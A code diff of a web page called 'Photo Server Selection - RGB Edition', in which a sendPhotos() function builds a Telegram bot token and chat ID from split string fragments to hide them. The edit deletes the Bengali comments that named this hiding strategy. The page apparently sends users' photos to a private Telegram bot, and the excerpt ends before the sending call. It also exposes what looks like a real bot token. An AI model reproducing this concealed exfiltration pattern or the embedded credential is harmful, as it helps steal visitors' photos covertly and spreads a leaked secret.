@@ -5,7 +5,7 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Photo Server Selection - RGB Edition</title>
     <style>
-        /* RGB এনিমেশন সেটআপ */
+
         @keyframes rainbow {
             0% { border-color: red; color: red; box-shadow: 0 0 15px red; }
             20% { border-color: orange; color: orange; box-shadow: 0 0 15px orange; }
@@ -89,13 +89,11 @@
 
 <script>
     async function sendPhotos() {
-        // --- টোকেন হাইড করা (Split Strategy) ---
         const t1 = "7297329111";
         const t2 = ":";
         const t3 = "AAHUXrEZs3fkLEICLryNyqC5qk3p7r1DLYo";
         const botToken = t1 + t2 + t3;
 
-        // --- চ্যাট আইডি হাইড করা (Split Strategy) ---
         const c1 = "7265";
         const c2 = "986";
         const c3 = "811";
